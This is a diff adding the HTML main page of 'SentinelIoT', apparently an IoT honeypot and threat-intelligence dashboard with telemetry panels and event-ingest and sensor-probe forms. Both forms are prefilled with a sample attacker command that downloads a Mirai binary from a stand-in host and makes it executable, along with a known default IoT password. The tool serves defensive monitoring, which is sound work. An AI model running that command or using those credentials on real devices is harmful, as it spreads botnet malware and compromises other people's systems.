@@ -1,0 +1,310 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>SentinelIoT — Live Honeypot & Threat Intelligence SOC</title>
+  <link rel="stylesheet" href="/css/style.css" />
+</head>
+<body>
+  <header class="topbar">
+    <div class="brand">
+      <div class="brand-shield">SI</div>
+      <div>
+        <div class="brand-title">SentinelIoT SOC</div>
+        <div class="brand-subtitle">Honeypot-to-Threat-Intel Platform</div>
+      </div>
+    </div>
+
+    <nav class="nav-links">
+      <a class="nav-link active" href="/index.html">Live Overview</a>
+      <a class="nav-link" href="/alerts.html">Alert Triage &amp; Containment</a>
+      <a class="nav-link" href="/reports.html">Threat Reports &amp; ML</a>
+    </nav>
+
+    <div class="topbar-actions">
+      <span id="ws-status" class="live-pill">
+        <span class="dot"></span>
+        <span>CONNECTING</span>
+      </span>
+      <button class="btn btn-sm" id="btn-open-probe">Probe Live Sensor</button>
+      <button class="btn btn-primary btn-sm" id="btn-open-ingest">+ Ingest Event</button>
+    </div>
+  </header>
+
+  <main class="container">
+    <div class="page-header">
+      <div>
+        <h1>IoT Security Operations Center</h1>
+        <p>Real-time multi-protocol honeypot telemetry, ML attack classification, risk scoring, and MITRE ATT&amp;CK intelligence.</p>
+      </div>
+      <div class="toolbar">
+        <label class="btn btn-sm" style="cursor: pointer;">
+          Upload JSONL
+          <input type="file" id="jsonl-upload" accept=".jsonl,.log,.txt" hidden />
+        </label>
+        <button class="btn btn-sm" id="btn-refresh">Refresh</button>
+      </div>
+    </div>
+
+    <!-- KPI Cards -->
+    <section class="kpi-grid">
+      <div class="kpi-card">
+        <div class="kpi-label">Total Telemetry Events</div>
+        <div class="kpi-value" id="kpi-total">0</div>
+        <div class="kpi-sub"><span id="kpi-unique-ips">0</span> unique attacker IPs</div>
+      </div>
+      <div class="kpi-card danger">
+        <div class="kpi-label">Critical &amp; High Threats</div>
+        <div class="kpi-value" id="kpi-crit-high">0</div>
+        <div class="kpi-sub"><span id="kpi-critical">0</span> critical · <span id="kpi-high">0</span> high</div>
+      </div>
+      <div class="kpi-card warning">
+        <div class="kpi-label">Open Triage Alerts</div>
+        <div class="kpi-value" id="kpi-open-alerts">0</div>
+        <div class="kpi-sub"><span id="kpi-resolved-alerts">0</span> resolved incidents</div>
+      </div>
+      <div class="kpi-card success">
+        <div class="kpi-label">Active IP Containment</div>
+        <div class="kpi-value" id="kpi-blocked-ips">0</div>
+        <div class="kpi-sub">Blocked source hosts</div>
+      </div>
+      <div class="kpi-card">
+        <div class="kpi-label">Mean Risk / ML Confidence</div>
+        <div class="kpi-value" id="kpi-avg-risk">0</div>
+        <div class="kpi-sub">Avg classifier confidence: <span id="kpi-avg-conf">0%</span></div>
+      </div>
+    </section>
+
+    <!-- Embedded Honeypot Sensors -->
+    <section class="card" style="margin-bottom: 18px;">
+      <div class="card-header">
+        <div class="card-title">
+          <span>Embedded IoT Honeypot Sensors</span>
+          <span class="badge badge-neutral" id="sensor-summary-badge">0 / 4 ACTIVE</span>
+        </div>
+        <div class="toolbar">
+          <button class="btn btn-success btn-sm" id="btn-sensors-start">Start Sensors</button>
+          <button class="btn btn-danger btn-sm" id="btn-sensors-stop">Stop Sensors</button>
+        </div>
+      </div>
+      <div class="card-body">
+        <div class="sensor-grid" id="sensor-grid">
+          <div class="empty-state">Loading honeypot sensor status...</div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Analytics Row -->
+    <section class="grid-2">
+      <div class="card">
+        <div class="card-header">
+          <div class="card-title">Attack Volume &amp; High-Severity Timeline</div>
+          <span class="mono" style="font-size: 11px; color: var(--text-muted);">UTC Hourly Buckets</span>
+        </div>
+        <div class="card-body">
+          <div class="chart-box">
+            <canvas id="timeline-chart"></canvas>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-header">
+          <div class="card-title">Attack Category Distribution</div>
+          <span class="mono" style="font-size: 11px; color: var(--text-muted);">ML Classifier Output</span>
+        </div>
+        <div class="card-body">
+          <div class="dist-list" id="attack-dist"></div>
+          <hr style="border: none; border-top: 1px solid var(--border-subtle); margin: 16px 0;" />
+          <div style="font-size: 12px; font-weight: 600; color: var(--text-secondary); margin-bottom: 8px;">Protocols Targeted</div>
+          <div class="ioc-chips" id="protocol-chips"></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Live Feed & Top Attackers -->
+    <section class="grid-2">
+      <div class="card">
+        <div class="card-header">
+          <div class="card-title">Live Threat Event Stream</div>
+          <a href="/alerts.html" class="btn btn-sm">Open Alert Triage →</a>
+        </div>
+        <div class="table-wrap">
+          <table>
+            <thead>
+              <tr>
+                <th>ID</th>
+                <th>Time (UTC)</th>
+                <th>Source IP</th>
+                <th>Protocol</th>
+                <th>Classification</th>
+                <th>Risk</th>
+                <th>MITRE</th>
+              </tr>
+            </thead>
+            <tbody id="live-events-tbody">
+              <tr><td colspan="7" class="empty-state">Loading live events...</td></tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-header">
+          <div class="card-title">Top Threat Actors &amp; Containment</div>
+          <a href="/alerts.html#blocklist" class="btn btn-sm">Manage Blocklist</a>
+        </div>
+        <div class="table-wrap">
+          <table>
+            <thead>
+              <tr>
+                <th>Source IP</th>
+                <th>Events</th>
+                <th>Max Risk</th>
+                <th>Action</th>
+              </tr>
+            </thead>
+            <tbody id="top-attackers-tbody">
+              <tr><td colspan="4" class="empty-state">Loading attacker telemetry...</td></tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <!-- Event Detail Slide-over Drawer -->
+  <div class="backdrop" id="event-drawer-backdrop">
+    <aside class="drawer">
+      <div class="panel-header">
+        <div>
+          <div class="card-title" id="drawer-title">Event Inspection</div>
+          <div class="mono" style="font-size: 11px; color: var(--text-muted);" id="drawer-subtitle"></div>
+        </div>
+        <button class="btn btn-sm" id="btn-close-drawer">Close</button>
+      </div>
+      <div class="panel-body" id="drawer-body"></div>
+      <div class="panel-footer">
+        <button class="btn btn-danger btn-sm" id="btn-drawer-block">Block Source IP</button>
+        <a class="btn btn-primary btn-sm" id="btn-drawer-report" href="/reports.html">Full Threat Report →</a>
+      </div>
+    </aside>
+  </div>
+
+  <!-- Ingest Event Modal -->
+  <div class="backdrop center" id="ingest-modal-backdrop">
+    <div class="modal">
+      <div class="panel-header">
+        <div class="card-title">Ingest Security Telemetry Event</div>
+        <button class="btn btn-sm" data-close-modal="ingest-modal-backdrop">✕</button>
+      </div>
+      <form id="ingest-form">
+        <div class="panel-body">
+          <div class="form-grid">
+            <div class="form-field">
+              <label>Source IP</label>
+              <input class="input mono" name="source_ip" value="45.155.205.91" required />
+            </div>
+            <div class="form-field">
+              <label>Protocol</label>
+              <select class="select" name="protocol">
+                <option value="telnet">telnet</option>
+                <option value="ssh">ssh</option>
+                <option value="http">http</option>
+                <option value="mqtt">mqtt</option>
+                <option value="tcp">tcp</option>
+              </select>
+            </div>
+            <div class="form-field">
+              <label>Event Type</label>
+              <select class="select" name="event_type">
+                <option value="command_execution">command_execution</option>
+                <option value="authentication">authentication</option>
+                <option value="port_scan">port_scan</option>
+                <option value="connection">connection</option>
+              </select>
+            </div>
+            <div class="form-field">
+              <label>Username</label>
+              <input class="input mono" name="username" value="root" />
+            </div>
+            <div class="form-field">
+              <label>Failed Logins</label>
+              <input class="input mono" type="number" min="0" name="failed_logins" value="12" />
+            </div>
+            <div class="form-field">
+              <label>Unique Ports</label>
+              <input class="input mono" type="number" min="0" name="unique_ports" value="1" />
+            </div>
+            <div class="form-field full">
+              <label>Shell Command</label>
+              <input class="input mono" name="shell_command" value="wget http://198.51.100.77/bins/mirai.arm7 -O /tmp/m && chmod +x /tmp/m" />
+            </div>
+            <div class="form-field full">
+              <label>Payload URL (auto-extracted if omitted)</label>
+              <input class="input mono" name="payload_url" value="http://198.51.100.77/bins/mirai.arm7" />
+            </div>
+          </div>
+        </div>
+        <div class="panel-footer">
+          <button type="button" class="btn" data-close-modal="ingest-modal-backdrop">Cancel</button>
+          <button type="submit" class="btn btn-primary">Analyze &amp; Ingest</button>
+        </div>
+      </form>
+    </div>
+  </div>
+
+  <!-- Probe Live Honeypot Modal -->
+  <div class="backdrop center" id="probe-modal-backdrop">
+    <div class="modal">
+      <div class="panel-header">
+        <div class="card-title">Probe Live TCP Honeypot Sensor</div>
+        <button class="btn btn-sm" data-close-modal="probe-modal-backdrop">✕</button>
+      </div>
+      <form id="probe-form">
+        <div class="panel-body">
+          <p style="color: var(--text-secondary); font-size: 13px;">
+            Opens an actual TCP socket connection to the running embedded IoT honeypot listener, exchanges protocol banners/commands, and streams the resulting threat intelligence live.
+          </p>
+          <div class="form-grid">
+            <div class="form-field">
+              <label>Target Sensor Protocol</label>
+              <select class="select" name="protocol" id="probe-protocol">
+                <option value="telnet">Telnet (:2323)</option>
+                <option value="ssh">Dropbear SSH (:2222)</option>
+                <option value="http">IoT Router HTTP (:8088)</option>
+                <option value="mqtt">MQTT Broker (:18830)</option>
+              </select>
+            </div>
+            <div class="form-field">
+              <label>Username / Client ID</label>
+              <input class="input mono" name="username" value="root" />
+            </div>
+            <div class="form-field">
+              <label>Password</label>
+              <input class="input mono" name="password" value="xc3511" />
+            </div>
+            <div class="form-field">
+              <label>HTTP Path (HTTP only)</label>
+              <input class="input mono" name="path" value="/cgi-bin/luci" />
+            </div>
+            <div class="form-field full">
+              <label>Simulated Attacker Command / Payload</label>
+              <input class="input mono" name="command" value="wget http://198.51.100.77/bins/mirai.arm7 -O /tmp/m && chmod +x /tmp/m" />
+            </div>
+          </div>
+          <div id="probe-result" class="code-block" style="display: none;"></div>
+        </div>
+        <div class="panel-footer">
+          <button type="button" class="btn" data-close-modal="probe-modal-backdrop">Close</button>
+          <button type="submit" class="btn btn-primary">Send Real TCP Probe</button>
+        </div>
+      </form>
+    </div>
+  </div>
+
+  <div class="toast-stack" id="toast-stack"></div>
+  <script src="/js/dashboard.js"></script>
+</body>
+</html>
